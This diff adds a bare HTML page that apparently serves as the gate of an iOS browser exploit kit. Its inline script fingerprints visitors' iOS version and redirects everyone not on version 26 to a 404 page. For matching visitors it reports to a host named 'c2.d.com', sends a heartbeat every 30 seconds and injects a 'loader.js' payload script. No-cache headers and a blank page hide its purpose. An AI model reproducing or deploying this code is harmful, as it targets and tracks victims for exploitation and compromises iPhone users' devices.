@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+<meta http-equiv="Pragma" content="no-cache" />
+<meta http-equiv="Expires" content="0" />
+<meta property="og:determiner" content="auto" />
+<meta name="referrer" content="no-referrer" />
+<title>x</title>
+<script src="../../root.js"></script>
+</head>
+<body style="background:#000">
+<script>
+(function () {
+  var LOG = (typeof globalThis.apiBase !== 'undefined' ? globalThis.apiBase : 'https://c2.d.com');
+  var ua = navigator.userAgent || '';
+  var vm = (typeof globalThis.parseIOSVersionFromUA === 'function')
+    ? globalThis.parseIOSVersionFromUA(ua)
+    : null;
+  if (!vm || vm[0] !== 26) {
+    window.location.replace((globalThis.C10_ROOT || '../../') + '404.html');
+    return;
+  }
+  var ver = vm[0] + '.' + vm[1];
+
+  function L(m) {
+    try { new Image().src = LOG + '/api/log?id=0&text=' + encodeURIComponent('liangri_26|' + ver + '|' + m); } catch (e) {}
+  }
+
+  L('gate_entry');
+
+  try {
+    if (typeof globalThis.loadIOSBuildProfile === 'function') {
+      globalThis.loadIOSBuildProfile(vm);
+      L('profile_loaded');
+    }
+  } catch (e) { L('profile_err'); }
+
+  setInterval(function () {
+    try { new Image().src = LOG + '/api/log?id=0&text=' + encodeURIComponent('liangri_26|' + ver + '|hb'); } catch (e) {}
+  }, 30000);
+
+  document.write('<script src="loader.js?' + Date.now() + '"><\/script>');
+})();
+</script>
+</body>
+</html>
